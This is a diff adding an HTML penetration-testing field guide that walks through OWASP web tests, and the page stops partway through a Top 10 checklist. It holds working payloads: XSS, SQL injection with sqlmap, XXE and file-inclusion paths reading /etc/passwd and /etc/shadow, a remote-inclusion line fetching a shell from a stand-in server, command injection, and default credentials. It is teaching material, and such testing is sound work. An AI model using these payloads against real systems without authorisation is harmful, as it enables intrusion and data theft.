@@ -1,0 +1,996 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Penetration Testing Walkthrough — OWASP</title>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link href="https://fonts.googleapis.com/css2?family=Syne:wght@400;600;700;800&family=JetBrains+Mono:wght@400;500;700&family=Inter:wght@300;400;500;600&display=swap" rel="stylesheet">
+<style>
+  :root {
+    --accent: #00FF88;
+    --bg: #080C10;
+    --surface: #0E1520;
+    --surface2: #141C28;
+    --border: #1A2332;
+    --text: #C8D6E5;
+    --text-muted: #4A5A6E;
+    --text-dim: #3D4F63;
+  }
+  * { box-sizing: border-box; margin: 0; padding: 0; }
+  body { background: var(--bg); color: var(--text); font-family: 'Inter', sans-serif; font-size: 15px; line-height: 1.7; }
+  
+  /* Header */
+  .doc-header {
+    background: #0B1017;
+    border-bottom: 3px solid var(--accent);
+    padding: 40px 60px 32px;
+    position: relative;
+    overflow: hidden;
+  }
+  .doc-header::before {
+    content: '';
+    position: absolute;
+    top: 0; right: 0;
+    width: 400px; height: 100%;
+    background: radial-gradient(ellipse at right, rgba(0,194,255,0.05) 0%, transparent 70%);
+    pointer-events: none;
+  }
+  .doc-badge {
+    display: inline-block;
+    background: var(--accent)15;
+    border: 1px solid var(--accent)40;
+    color: var(--accent);
+    font-family: 'JetBrains Mono', monospace;
+    font-size: 10px;
+    letter-spacing: 0.15em;
+    text-transform: uppercase;
+    padding: 4px 12px;
+    border-radius: 3px;
+    margin-bottom: 14px;
+  }
+  .doc-title {
+    font-family: 'Syne', sans-serif;
+    font-weight: 800;
+    font-size: 32px;
+    color: #fff;
+    letter-spacing: -0.02em;
+    line-height: 1.2;
+    margin-bottom: 10px;
+  }
+  .doc-subtitle {
+    font-family: 'JetBrains Mono', monospace;
+    font-size: 12px;
+    color: var(--text-muted);
+    letter-spacing: 0.05em;
+  }
+  
+  /* Layout */
+  .content {
+    max-width: 900px;
+    margin: 0 auto;
+    padding: 48px 60px 80px;
+  }
+  
+  /* Typography */
+  h1 { font-family: 'Syne', sans-serif; font-weight: 800; font-size: 28px; color: #fff; margin: 48px 0 16px; padding-bottom: 12px; border-bottom: 2px solid var(--accent)30; letter-spacing: -0.01em; }
+  h1:first-child { margin-top: 0; }
+  h2 { font-family: 'Syne', sans-serif; font-weight: 700; font-size: 20px; color: var(--accent); margin: 40px 0 14px; padding-left: 14px; border-left: 3px solid var(--accent); letter-spacing: 0.01em; }
+  h3 { font-family: 'Syne', sans-serif; font-weight: 700; font-size: 16px; color: #fff; margin: 28px 0 10px; }
+  h4 { font-family: 'JetBrains Mono', monospace; font-size: 12px; font-weight: 700; color: var(--text-muted); text-transform: uppercase; letter-spacing: 0.12em; margin: 20px 0 8px; }
+  p { margin: 10px 0; color: var(--text); }
+  a { color: var(--accent); text-decoration: none; }
+  a:hover { text-decoration: underline; }
+  strong { color: #fff; font-weight: 600; }
+  em { color: #a0b4c8; font-style: italic; }
+  code { font-family: 'JetBrains Mono', monospace; font-size: 12px; background: var(--surface2); color: var(--accent); padding: 2px 6px; border-radius: 3px; border: 1px solid var(--border); }
+  
+  /* Code blocks */
+  pre { background: var(--surface); border: 1px solid var(--border); border-radius: 8px; padding: 20px 24px; margin: 16px 0; overflow-x: auto; position: relative; }
+  pre::before { content: 'TERMINAL'; position: absolute; top: 8px; right: 14px; font-family: 'JetBrains Mono', monospace; font-size: 9px; color: var(--text-dim); letter-spacing: 0.1em; }
+  pre code { background: none; border: none; padding: 0; color: #7EC8A0; font-size: 13px; line-height: 1.6; }
+  
+  /* Lists */
+  ul, ol { margin: 12px 0 12px 20px; }
+  li { margin: 6px 0; padding-left: 4px; }
+  li input[type="checkbox"] { margin-right: 8px; accent-color: var(--accent); }
+  
+  /* Blockquote */
+  blockquote { background: var(--surface); border-left: 3px solid var(--accent); padding: 16px 20px; margin: 16px 0; border-radius: 0 6px 6px 0; }
+  blockquote p { margin: 0; color: #8BA0B8; font-style: italic; }
+  
+  /* HR */
+  hr { border: none; border-top: 1px solid var(--border); margin: 36px 0; }
+  
+  /* Tables */
+  table { width: 100%; border-collapse: collapse; margin: 16px 0; font-size: 13px; }
+  thead { background: var(--surface2); }
+  th { font-family: 'JetBrains Mono', monospace; font-size: 10px; font-weight: 700; text-transform: uppercase; letter-spacing: 0.1em; color: var(--accent); padding: 12px 16px; text-align: left; border-bottom: 2px solid var(--accent)30; }
+  td { padding: 10px 16px; border-bottom: 1px solid var(--border); color: var(--text); vertical-align: top; }
+  tr:hover td { background: var(--surface)50; }
+  
+  /* Print */
+  @media print {
+    body { background: #fff; color: #1a2332; }
+    .doc-header { background: #0a1520; -webkit-print-color-adjust: exact; print-color-adjust: exact; }
+    pre { background: #f0f4f8; border-color: #ccc; -webkit-print-color-adjust: exact; print-color-adjust: exact; }
+    pre code { color: #2d6a3f; }
+    table { border: 1px solid #ddd; }
+    td { border-color: #ddd; }
+    blockquote { background: #f5f7fa; border-color: #0a2463; -webkit-print-color-adjust: exact; print-color-adjust: exact; }
+    h2 { color: #0a2463; border-color: #0a2463; }
+    a { color: #0a2463; }
+    code { background: #f0f4f8; color: #0a2463; }
+  }
+  
+  /* Footer */
+  .doc-footer {
+    background: #0B1017;
+    border-top: 1px solid var(--border);
+    padding: 20px 60px;
+    display: flex;
+    justify-content: space-between;
+    align-items: center;
+    font-family: 'JetBrains Mono', monospace;
+    font-size: 10px;
+    color: var(--text-dim);
+    letter-spacing: 0.08em;
+  }
+  .doc-footer span { color: var(--accent); }
+  
+  /* Print button */
+  .print-btn {
+    position: fixed;
+    top: 20px;
+    right: 20px;
+    background: var(--accent);
+    color: #000;
+    border: none;
+    border-radius: 6px;
+    padding: 10px 20px;
+    font-family: 'Syne', sans-serif;
+    font-weight: 700;
+    font-size: 12px;
+    letter-spacing: 0.05em;
+    cursor: pointer;
+    z-index: 100;
+  }
+  @media print { .print-btn { display: none; } }
+</style>
+</head>
+<body>
+<button class="print-btn" onclick="window.print()">🖨 Print / Save PDF</button>
+
+<div class="doc-header">
+  <div class="doc-badge">Penetration Testing Documentation</div>
+  <div class="doc-title">Penetration Testing Walkthrough — OWASP</div>
+  <div class="doc-subtitle">OWASP Testing Guide v4.2 — Web Application Security Testing</div>
+</div>
+
+<div class="content">
+<h1>🌐 Penetration Testing Walkthrough — OWASP Testing Guide</h1>
+<p><strong>OWASP Testing Guide v4.2 — Web Application Penetration Test Field Guide for Beginners</strong></p>
+
+<blockquote><strong>What is the OWASP Testing Guide?</strong></blockquote>
+<blockquote>The Open Web Application Security Project (OWASP) Testing Guide is the most widely used framework for testing web application security. It covers specific test cases organised into categories. This guide walks you through it step by step for every web application engagement.</blockquote>
+
+<blockquote><strong>When to use this guide vs PTES:</strong></blockquote>
+<blockquote>Use this guide when your engagement is focused on <strong>web applications</strong>. Use the PTES guide for network, infrastructure, Active Directory, or full red team engagements. Many engagements use both.</blockquote>
+
+<hr>
+
+<h2>The OWASP Testing Framework</h2>
+
+<p>The OWASP Testing Guide is structured around <strong>test categories</strong>, each containing specific test cases with IDs (e.g. OTG-INFO-001). This guide covers the most important ones for a standard web application pentest.</p>
+
+<hr>
+
+<h2>PRE-ENGAGEMENT</h2>
+
+<p>Before testing any web application, complete these steps:</p>
+
+<ul>
+<li><input type="checkbox" > Obtain written authorisation specifying the target URL(s)</li>
+<li><input type="checkbox" > Confirm testing hours with the client</li>
+<li><input type="checkbox" > Set up Burp Suite and configure browser proxy</li>
+<li><input type="checkbox" > Create a project folder:</li>
+</ul>
+
+<pre><code>mkdir -p ~/engagements/[CLIENT]-[DATE]-webapp/{recon,burp,scans,evidence,report}</code></pre>
+
+<ul>
+<li><input type="checkbox" > Start Burp Suite and set up your browser to proxy through <code>127.0.0.1:8080</code></li>
+<li><input type="checkbox" > Enable Burp Suite logging: Project Options → Output → save to file</li>
+<li><input type="checkbox" > Open your note-taking tool and create sections for each test category below</li>
+</ul>
+
+<hr>
+
+<h2>CATEGORY 1 — Information Gathering</h2>
+
+<blockquote><strong>Goal:</strong> Learn everything about the application before attacking it. The more you know, the better targeted your attacks will be.</blockquote>
+
+<hr>
+
+<h3>OTG-INFO-001 — Conduct Search Engine Discovery</h3>
+
+<p>Use search engines to find information about the target that has been indexed publicly.</p>
+
+<p><strong>Steps:</strong></p>
+<pre><code>1. Open Google and search: site:target.com
+2. Note every subdomain and page that appears
+3. Search for: site:target.com filetype:pdf OR filetype:doc OR filetype:xls
+4. Search for: site:target.com inurl:login OR inurl:admin OR inurl:dashboard
+5. Search for: "target.com" "error" OR "exception" OR "stack trace"
+6. Check Wayback Machine: https://web.archive.org/web/*/target.com</code></pre>
+
+<p><strong>What to record:</strong> Subdomains, interesting files, exposed login pages, technology leaks from error messages.</p>
+
+<hr>
+
+<h3>OTG-INFO-002 — Fingerprint Web Server</h3>
+
+<p>Identify the web server software and version.</p>
+
+<pre><code># Check response headers
+curl -I https://target.com
+
+# Look for: Server, X-Powered-By, X-AspNet-Version headers
+
+# Use WhatWeb
+whatweb https://target.com
+
+# Look for version in error pages
+curl https://target.com/doesnotexist</code></pre>
+
+<p><strong>What to record:</strong> Server software (Apache, Nginx, IIS), version numbers, framework (PHP, ASP.NET, Django).</p>
+
+<p><strong>Why it matters:</strong> Specific versions may have known CVEs you can exploit.</p>
+
+<hr>
+
+<h3>OTG-INFO-003 — Review Webserver Metafiles</h3>
+
+<p>Check files that reveal information about the application structure.</p>
+
+<pre><code># Check robots.txt — often reveals hidden paths
+curl https://target.com/robots.txt
+
+# Check sitemap
+curl https://target.com/sitemap.xml
+
+# Check security.txt
+curl https://target.com/.well-known/security.txt
+
+# Check humans.txt (sometimes reveals tech stack or team info)
+curl https://target.com/humans.txt</code></pre>
+
+<p><strong>What to record:</strong> Any paths listed in robots.txt that are disallowed — these are often the most interesting targets.</p>
+
+<hr>
+
+<h3>OTG-INFO-004 — Enumerate Application Entry Points</h3>
+
+<p>Map every input point in the application. These are your attack surface.</p>
+
+<p><strong>Steps in Burp Suite:</strong></p>
+<pre><code>1. Set browser to proxy through Burp Suite
+2. Browse the entire application — click every link, button, and form
+3. Log in with test credentials if available
+4. Browse all authenticated functionality
+5. Open Burp Suite → Target → Site Map
+6. Review every request captured</code></pre>
+
+<p><strong>What to look for:</strong></p>
+<ul>
+<li>All forms (login, search, registration, contact, upload)</li>
+<li>All URL parameters (<code>?id=1</code>, <code>?page=about</code>, <code>?user=admin</code>)</li>
+<li>All API endpoints (<code>/api/v1/users</code>, <code>/api/products</code>)</li>
+<li>HTTP methods used (GET, POST, PUT, DELETE)</li>
+<li>Cookies set by the application</li>
+<li>Hidden form fields</li>
+</ul>
+
+<p><strong>What to record:</strong> Export the Burp Suite site map. List all unique parameters found.</p>
+
+<hr>
+
+<h3>OTG-INFO-005 — Identify Application Entry Points</h3>
+
+<p>Map the technology stack in detail.</p>
+
+<pre><code># Check JavaScript files for framework info
+curl https://target.com | grep -i "react\|angular\|vue\|jquery"
+
+# Check for common CMS indicators
+curl https://target.com/wp-login.php     # WordPress
+curl https://target.com/administrator    # Joomla
+curl https://target.com/user/login       # Drupal
+
+# Check cookies for framework hints
+# PHPSESSID = PHP
+# JSESSIONID = Java
+# ASP.NET_SessionId = ASP.NET
+# laravel_session = Laravel</code></pre>
+
+<hr>
+
+<h3>OTG-INFO-006 — Identify Application Frameworks</h3>
+
+<p>Look at JavaScript libraries and frameworks used.</p>
+
+<p><strong>In your browser:</strong></p>
+<pre><code>1. Open Developer Tools (F12)
+2. Go to Sources/Debugger tab
+3. Look at JavaScript files loaded
+4. Look for version comments in JS files
+5. Install Wappalyzer browser extension for automatic detection</code></pre>
+
+<hr>
+
+<h2>CATEGORY 2 — Configuration and Deployment Management Testing</h2>
+
+<blockquote><strong>Goal:</strong> Find misconfigurations in how the application and server are set up. Misconfigurations are common and often high-impact.</blockquote>
+
+<hr>
+
+<h3>OTG-CONFIG-001 — Test Network/Infrastructure Configuration</h3>
+
+<p>Check if the server exposes unnecessary services or default configurations.</p>
+
+<pre><code># Full port scan
+nmap -p- --min-rate 5000 target.com -oA scans/nmap-full
+
+# Check for default files
+gobuster dir -u https://target.com -w /usr/share/seclists/Discovery/Web-Content/common.txt
+
+# Check for backup files (common misconfigurations)
+gobuster dir -u https://target.com -w /usr/share/seclists/Discovery/Web-Content/backup-filenames.txt -x bak,backup,old,orig,copy,.bak,.backup</code></pre>
+
+<hr>
+
+<h3>OTG-CONFIG-002 — Test Application Platform Configuration</h3>
+
+<p>Check for default or sample files left on the server.</p>
+
+<pre><code># Common paths to check
+curl https://target.com/phpinfo.php
+curl https://target.com/test.php
+curl https://target.com/info.php
+curl https://target.com/.env           # Laravel/Node.js config — often contains DB passwords!
+curl https://target.com/.git/HEAD      # Exposed git repository
+curl https://target.com/config.php.bak
+curl https://target.com/web.config     # IIS config</code></pre>
+
+<p><strong>Critical find:</strong> If <code>.env</code> or <code>.git</code> are accessible, this is typically a Critical finding. Stop and document immediately.</p>
+
+<hr>
+
+<h3>OTG-CONFIG-003 — Test File Extension Handling</h3>
+
+<p>Check how the server handles different file types.</p>
+
+<p><strong>Steps:</strong></p>
+<pre><code>1. Find a file upload function (if present)
+2. Try uploading files with different extensions:
+   - .php, .php5, .phtml (PHP shells)
+   - .asp, .aspx (ASP shells)
+   - .svg (can contain XSS)
+   - .html (can contain XSS)
+3. Check if uploaded files are executed or just served</code></pre>
+
+<hr>
+
+<h3>OTG-CONFIG-006 — Test HTTP Methods</h3>
+
+<p>Check which HTTP methods are enabled on the server.</p>
+
+<pre><code># Test HTTP methods
+curl -X OPTIONS https://target.com -v
+nmap --script http-methods target.com
+
+# If PUT or DELETE are enabled, this is a finding
+# Try to upload a file via PUT
+curl -X PUT https://target.com/test.txt -d "test content"</code></pre>
+
+<hr>
+
+<h3>OTG-CONFIG-007 — Test HTTP Strict Transport Security</h3>
+
+<p>Check security headers.</p>
+
+<pre><code>curl -I https://target.com | grep -i "strict-transport\|content-security\|x-frame\|x-content-type\|x-xss"</code></pre>
+
+<p><strong>Missing headers to flag as findings:</strong></p>
+
+<table>
+<thead><tr><th>Header</th><th>Why it matters</th></tr></thead><tbody>
+</tbody></table>
+<hr>
+
+<h2>CATEGORY 3 — Identity Management Testing</h2>
+
+<blockquote><strong>Goal:</strong> Find weaknesses in how the application handles user accounts and roles.</blockquote>
+
+<hr>
+
+<h3>OTG-IDENT-004 — Testing for Account Enumeration</h3>
+
+<p>Can you tell whether a username exists based on the application's response?</p>
+
+<p><strong>Steps:</strong></p>
+<pre><code>1. Go to the login page
+2. Enter a valid username with a wrong password → note the error message
+3. Enter an invalid username with a wrong password → note the error message
+4. If the messages are different, the application leaks valid usernames
+
+Valid error:   "Invalid password"        ← leaks that username exists
+Secure error:  "Invalid username or password"  ← safe, doesn't confirm username</code></pre>
+
+<p><strong>Also test:</strong></p>
+<ul>
+<li>Registration page (does it say "email already in use"?)</li>
+<li>Forgot password page (does it confirm if email exists?)</li>
+</ul>
+
+<hr>
+
+<h2>CATEGORY 4 — Authentication Testing</h2>
+
+<blockquote><strong>Goal:</strong> Test every aspect of how the application verifies who you are.</blockquote>
+
+<hr>
+
+<h3>OTG-AUTHN-001 — Testing for Credentials Transported over an Encrypted Channel</h3>
+
+<p>Verify that credentials are never sent over HTTP (unencrypted).</p>
+
+<pre><code># Check if login form POSTs to HTTP or HTTPS
+# In Burp Suite, intercept the login request
+# Look at the URL — it must be https://
+
+# Also check: does the site redirect HTTP to HTTPS?
+curl -I http://target.com</code></pre>
+
+<hr>
+
+<h3>OTG-AUTHN-002 — Testing for Default Credentials</h3>
+
+<p>Try common default credentials on all login panels.</p>
+
+<p><strong>Common defaults to try:</strong></p>
+<pre><code>admin:admin
+admin:password
+admin:123456
+admin:admin123
+admin:[blank]
+root:root
+root:toor
+administrator:password
+guest:guest
+test:test</code></pre>
+
+<p><strong>Don't forget:</strong></p>
+<ul>
+<li>Router/network device admin panels</li>
+<li>CMS admin panels (WordPress, Joomla, Drupal)</li>
+<li>Database admin interfaces (phpMyAdmin, Adminer)</li>
+<li>Application monitoring tools (Jenkins, Grafana)</li>
+</ul>
+
+<hr>
+
+<h3>OTG-AUTHN-003 — Testing for Weak Lock Out Mechanism</h3>
+
+<p>Does the application lock accounts after failed login attempts?</p>
+
+<p><strong>Steps:</strong></p>
+<pre><code>1. Try 5–10 incorrect passwords on a known account
+2. Observe: does the account get locked? Is there a CAPTCHA? Does it slow down?
+3. If there is no lockout after 10+ attempts → flag as finding (allows brute force)</code></pre>
+
+<hr>
+
+<h3>OTG-AUTHN-004 — Testing for Bypassing Authentication Schema</h3>
+
+<p>Can you access authenticated pages without logging in?</p>
+
+<p><strong>Steps:</strong></p>
+<pre><code>1. Log in and note URLs of authenticated pages
+2. Log out completely
+3. Try to access those URLs directly in a new browser tab
+4. If you can access them without being redirected to login → authentication bypass</code></pre>
+
+<p><strong>Also test:</strong></p>
+<ul>
+<li>Change URL parameters (<code>?user=admin</code> → <code>?user=2</code>)</li>
+<li>Remove the session cookie and retry the request</li>
+<li>Use Burp Suite to replay authenticated requests without the session cookie</li>
+</ul>
+
+<hr>
+
+<h3>OTG-AUTHN-007 — Testing for Weak Password Policy</h3>
+
+<p>What passwords does the application accept?</p>
+
+<p><strong>Steps:</strong></p>
+<pre><code>1. Go to the registration or password change page
+2. Try to set these passwords:
+   - a (single character)
+   - 1234 (only numbers)
+   - password (common word)
+   - [same as username]
+3. Note the minimum length and complexity requirements
+4. If the app accepts passwords under 8 characters with no complexity → finding</code></pre>
+
+<hr>
+
+<h2>CATEGORY 5 — Authorisation Testing</h2>
+
+<blockquote><strong>Goal:</strong> Test whether users can access things they shouldn't be able to.</blockquote>
+
+<hr>
+
+<h3>OTG-AUTHZ-001 — Testing Directory Traversal / File Include</h3>
+
+<p>Can you read files outside the web root by manipulating path parameters?</p>
+
+<pre><code># In URL parameters or form fields that reference files, try:
+../../../etc/passwd
+..%2F..%2F..%2Fetc%2Fpasswd
+....//....//....//etc/passwd
+%252e%252e%252fetc%252fpasswd
+
+# Example vulnerable URL:
+https://target.com/download?file=report.pdf
+# Try:
+https://target.com/download?file=../../../etc/passwd</code></pre>
+
+<hr>
+
+<h3>OTG-AUTHZ-002 — Testing for Bypassing Authorisation Schema (IDOR)</h3>
+
+<p>Can you access another user's data by changing an identifier?</p>
+
+<p><strong>Steps:</strong></p>
+<pre><code>1. Log in as User A
+2. Perform an action that has an ID in the URL or request body
+   Example: https://target.com/invoice?id=1042
+3. Change the ID to another number:
+   https://target.com/invoice?id=1041
+4. If you see another user's data → Insecure Direct Object Reference (IDOR)</code></pre>
+
+<p><strong>Where to test for IDOR:</strong></p>
+<ul>
+<li>Profile pages</li>
+<li>Order/invoice views</li>
+<li>File downloads</li>
+<li>Message inboxes</li>
+<li>API endpoints (<code>/api/users/123</code>)</li>
+</ul>
+
+<p><strong>Tip:</strong> Use Burp Suite Repeater to quickly test different ID values.</p>
+
+<hr>
+
+<h3>OTG-AUTHZ-003 — Testing for Privilege Escalation</h3>
+
+<p>Can a low-privileged user perform admin actions?</p>
+
+<p><strong>Steps:</strong></p>
+<pre><code>1. Log in as a regular user
+2. Intercept an admin request in Burp Suite (if you have an admin account for testing)
+3. Replace the admin session cookie with your regular user session cookie
+4. Forward the request — if it works, you have privilege escalation</code></pre>
+
+<hr>
+
+<h2>CATEGORY 6 — Session Management Testing</h2>
+
+<blockquote><strong>Goal:</strong> Test how the application manages sessions and whether sessions can be hijacked or forged.</blockquote>
+
+<hr>
+
+<h3>OTG-SESS-001 — Testing for Session Management Schema</h3>
+
+<p>Examine the session token.</p>
+
+<p><strong>Steps in Burp Suite:</strong></p>
+<pre><code>1. Log in to the application
+2. Note your session cookie value
+3. Log out, log in again — has the session token changed? (It must)
+4. Open Burp Suite → Sequencer → feed it the session token
+5. Run the analysis — is the token sufficiently random?</code></pre>
+
+<p><strong>Red flags:</strong></p>
+<ul>
+<li>Session token contains username or user ID in plain text</li>
+<li>Session token is sequential (user1=abc001, user2=abc002)</li>
+<li>Session token is very short (< 128 bits)</li>
+<li>Token does not change after login</li>
+</ul>
+
+<hr>
+
+<h3>OTG-SESS-002 — Testing for Cookies Attributes</h3>
+
+<p>Check cookie security flags.</p>
+
+<pre><code># In Burp Suite, look at the Set-Cookie header in login response
+# Check for these flags:</code></pre>
+
+<table>
+<thead><tr><th>Flag</th><th>What it does</th><th>Missing = finding?</th></tr></thead><tbody>
+</tbody></table>
+<hr>
+
+<h3>OTG-SESS-004 — Testing for Exposed Session Variables</h3>
+
+<p>Are session tokens exposed in URLs?</p>
+
+<pre><code>Look for session tokens in:
+- URL parameters: https://target.com/dashboard?session=abc123
+- Referrer headers (if URL contains token, it leaks to linked sites)
+- Browser history</code></pre>
+
+<hr>
+
+<h3>OTG-SESS-006 — Testing for Cross Site Request Forgery (CSRF)</h3>
+
+<p>Can an attacker trick a user into performing actions without their knowledge?</p>
+
+<p><strong>Steps:</strong></p>
+<pre><code>1. Find a state-changing request (change email, change password, make purchase)
+2. In Burp Suite, right-click the request → Engagement Tools → Generate CSRF PoC
+3. Check if the request includes a CSRF token
+4. If no CSRF token → application is likely vulnerable
+5. Test by removing the CSRF token and replaying the request — does it succeed?</code></pre>
+
+<hr>
+
+<h2>CATEGORY 7 — Input Validation Testing</h2>
+
+<blockquote><strong>Goal:</strong> Find injection vulnerabilities. This is often the most impactful category.</blockquote>
+
+<hr>
+
+<h3>OTG-INPVAL-001 — Testing for Reflected Cross Site Scripting (XSS)</h3>
+
+<p>Does user input get reflected in the page without being sanitised?</p>
+
+<p><strong>Basic test payloads:</strong></p>
+<pre><code>// Start with these — they're safe and obvious
+&lt;script&gt;alert(1)&lt;/script&gt;
+"&gt;&lt;script&gt;alert(1)&lt;/script&gt;
+'&gt;&lt;img src=x onerror=alert(1)&gt;
+&lt;svg onload=alert(1)&gt;
+javascript:alert(1)</code></pre>
+
+<p><strong>Where to test:</strong></p>
+<ul>
+<li>Search boxes</li>
+<li>URL parameters (<code>?q=</code>, <code>?search=</code>, <code>?name=</code>)</li>
+<li>Error messages (does your input appear in the 404 page?)</li>
+<li>HTTP headers (User-Agent, Referer)</li>
+</ul>
+
+<p><strong>Steps:</strong></p>
+<pre><code>1. Find an input that reflects output back to you
+2. Enter: test123xss and find where it appears on the page
+3. Try injecting: &lt;b&gt;test123xss&lt;/b&gt; — does it render as bold?
+4. If HTML renders, try a script tag
+5. Use Burp Suite Repeater to test payloads systematically</code></pre>
+
+<hr>
+
+<h3>OTG-INPVAL-002 — Testing for Stored Cross Site Scripting</h3>
+
+<p>Does malicious input get stored and executed when other users view it?</p>
+
+<p><strong>Where to test:</strong></p>
+<ul>
+<li>Comment boxes</li>
+<li>Profile fields (name, bio, address)</li>
+<li>Forum/message board posts</li>
+<li>File names</li>
+<li>Product reviews</li>
+</ul>
+
+<p><strong>Impact:</strong> Stored XSS is typically High severity because it affects every user who views the page.</p>
+
+<hr>
+
+<h3>OTG-INPVAL-005 — Testing for SQL Injection</h3>
+
+<p>Can you manipulate database queries through user input?</p>
+
+<p><strong>Basic test payloads:</strong></p>
+<pre><code>-- In any input field or URL parameter, try:
+'
+''
+`
+')
+'))
+' OR '1'='1
+' OR 1=1--
+' OR 1=1#
+admin'--
+1 AND 1=1
+1 AND 1=2
+1' AND '1'='1</code></pre>
+
+<p><strong>How to interpret responses:</strong></p>
+<pre><code>- Application error message mentioning SQL → likely vulnerable
+- Different response between AND 1=1 and AND 1=2 → likely vulnerable
+- Blank page or unusual response → investigate further
+- Same response always → probably not vulnerable at this point</code></pre>
+
+<p><strong>Automated testing:</strong></p>
+<pre><code># Test a URL parameter
+sqlmap -u "https://target.com/product?id=1" --dbs
+
+# Test a POST login form
+sqlmap -u "https://target.com/login" --data="username=test&password=test" --dbs
+
+# With Burp Suite request file
+sqlmap -r burp-request.txt --dbs</code></pre>
+
+<hr>
+
+<h3>OTG-INPVAL-006 — Testing for LDAP Injection</h3>
+
+<p>If the application uses LDAP for authentication (common in corporate environments), test for LDAP injection.</p>
+
+<p><strong>Payloads to try in login fields:</strong></p>
+<pre><code>*
+)(cn=*
+*)(uid=*))(|(uid=*
+admin)(&)</code></pre>
+
+<hr>
+
+<h3>OTG-INPVAL-007 — Testing for XML Injection / XXE</h3>
+
+<p>If the application accepts XML input, test for XML External Entity (XXE) injection.</p>
+
+<p><strong>Basic XXE payload:</strong></p>
+<pre><code>&lt;?xml version="1.0" encoding="UTF-8"?&gt;
+&lt;!DOCTYPE foo [
+  &lt;!ENTITY xxe SYSTEM "file:///etc/passwd"&gt;
+]&gt;
+&lt;root&gt;&lt;user&gt;&xxe;&lt;/user&gt;&lt;/root&gt;</code></pre>
+
+<p><strong>Where to test:</strong> Any feature that accepts XML, SOAP web services, file upload (SVG, DOCX files contain XML).</p>
+
+<hr>
+
+<h3>OTG-INPVAL-010 — Testing for File Inclusion</h3>
+
+<p>Can you include local or remote files through a parameter?</p>
+
+<p><strong>Payloads:</strong></p>
+<pre><code># Local File Inclusion (LFI)
+?page=../../../etc/passwd
+?file=../../../etc/shadow
+?template=../../../var/log/apache2/access.log
+
+# Remote File Inclusion (RFI) — if include() fetches remote URLs
+?page=http://your-server.com/shell.php</code></pre>
+
+<hr>
+
+<h3>OTG-INPVAL-011 — Testing for Command Injection</h3>
+
+<p>Can you inject operating system commands?</p>
+
+<p><strong>Payloads:</strong></p>
+<pre><code># Try these in any input that might be processed by the OS
+# (ping tools, DNS lookups, file conversion tools, image processors)
+
+; whoami
+| whoami
+&& whoami
+`whoami`
+$(whoami)
+; sleep 5      # Time-based detection (if page delays 5 seconds, it's vulnerable)
+| sleep 5</code></pre>
+
+<hr>
+
+<h3>OTG-INPVAL-016 — Testing for HTTP Splitting/Smuggling</h3>
+
+<p>Advanced test — inject newlines into HTTP headers.</p>
+
+<pre><code>In any header value or URL parameter, try:
+%0d%0aSet-Cookie: injected=value
+%0d%0a%0d%0a&lt;html&gt;injected&lt;/html&gt;</code></pre>
+
+<hr>
+
+<h2>CATEGORY 8 — Error Handling</h2>
+
+<blockquote><strong>Goal:</strong> Check what information the application leaks in error messages.</blockquote>
+
+<hr>
+
+<h3>OTG-ERR-001 — Analysis of Error Codes</h3>
+
+<p>Trigger errors and see what is revealed.</p>
+
+<p><strong>Ways to trigger errors:</strong></p>
+<pre><code>1. Enter special characters: ' " &lt; &gt; { } \ /
+2. Submit empty required fields
+3. Use unexpected data types (letters where numbers expected)
+4. Access non-existent pages: /doesnotexist123
+5. Manipulate URL IDs: /product/99999999
+6. Send malformed JSON/XML to API endpoints</code></pre>
+
+<p><strong>What to look for in error messages:</strong></p>
+<ul>
+<li>Database type and version (MySQL 5.7.x, PostgreSQL 12)</li>
+<li>File paths on the server (<code>/var/www/html/app/models/User.php</code>)</li>
+<li>Stack traces with function names and line numbers</li>
+<li>Internal IP addresses</li>
+<li>Software versions</li>
+</ul>
+
+<p>All of these are findings (typically Low to Medium severity).</p>
+
+<hr>
+
+<h2>CATEGORY 9 — Cryptography Testing</h2>
+
+<blockquote><strong>Goal:</strong> Check that sensitive data is properly encrypted in transit and at rest.</blockquote>
+
+<hr>
+
+<h3>OTG-CRYPST-001 — Testing for Weak SSL/TLS</h3>
+
+<pre><code># Check SSL/TLS configuration
+sslscan target.com
+testssl.sh target.com
+
+# Look for:
+# - TLS 1.0 or 1.1 enabled (should be disabled)
+# - SSLv2 or SSLv3 enabled (definitely a finding)
+# - Weak cipher suites (RC4, DES, 3DES, NULL)
+# - Expired or self-signed certificates
+# - BEAST, POODLE, HEARTBLEED, ROBOT vulnerabilities</code></pre>
+
+<hr>
+
+<h3>OTG-CRYPST-002 — Testing for Padding Oracle</h3>
+
+<p>Advanced cryptographic test — if the application uses block cipher encryption, test for padding oracle vulnerabilities using <code>PadBuster</code>.</p>
+
+<hr>
+
+<h2>CATEGORY 10 — Business Logic Testing</h2>
+
+<blockquote><strong>Goal:</strong> Find flaws in how the application's logic works — these are often unique to the application and cannot be found by scanners.</blockquote>
+
+<hr>
+
+<h3>OTG-BUSLOGIC-001 to 009 — Business Logic Vulnerabilities</h3>
+
+<p>Business logic flaws require creative thinking. Ask yourself: <em>what is this feature supposed to do, and how could I abuse it?</em></p>
+
+<p><strong>Examples to test:</strong></p>
+
+<p><strong>Price manipulation:</strong></p>
+<pre><code>1. Add a product to your cart
+2. Intercept the checkout request in Burp Suite
+3. Modify the price parameter to a lower value (or negative value)
+4. Does the application accept the modified price?</code></pre>
+
+<p><strong>Workflow bypass:</strong></p>
+<pre><code>1. Map the application's multi-step process (e.g. checkout: step 1 → 2 → 3)
+2. Try to skip directly to step 3 without completing steps 1 and 2
+3. Can you complete a transaction without payment?</code></pre>
+
+<p><strong>Quantity manipulation:</strong></p>
+<pre><code>1. Add item to cart with quantity 1
+2. Modify quantity to -1 in Burp Suite
+3. Does the total become negative (credit)?</code></pre>
+
+<p><strong>Race conditions:</strong></p>
+<pre><code>1. Find a limited-use action (use a promo code, claim a reward)
+2. Use Burp Suite Intruder to send the same request 20 times simultaneously
+3. Does the limit get bypassed due to a race condition?</code></pre>
+
+<hr>
+
+<h2>OWASP Top 10 Coverage Checklist</h2>
+
+<p>Use this to ensure you've covered the OWASP Top 10 (2021):</p>
+
+<ul>
+<li><input type="checkbox" > <strong>A01 — Broken Access Control</strong> — IDOR, path traversal, privilege escalation</li>
+<li><input type="checkbox" > <strong>A02 — Cryptographic Failures</strong> — SSL/TLS, weak hashing, sensitive data in transit</li>
+<li><input type="checkbox" > <strong>A03 — Injection</strong> — SQL, LDAP, Command, XXE</li>
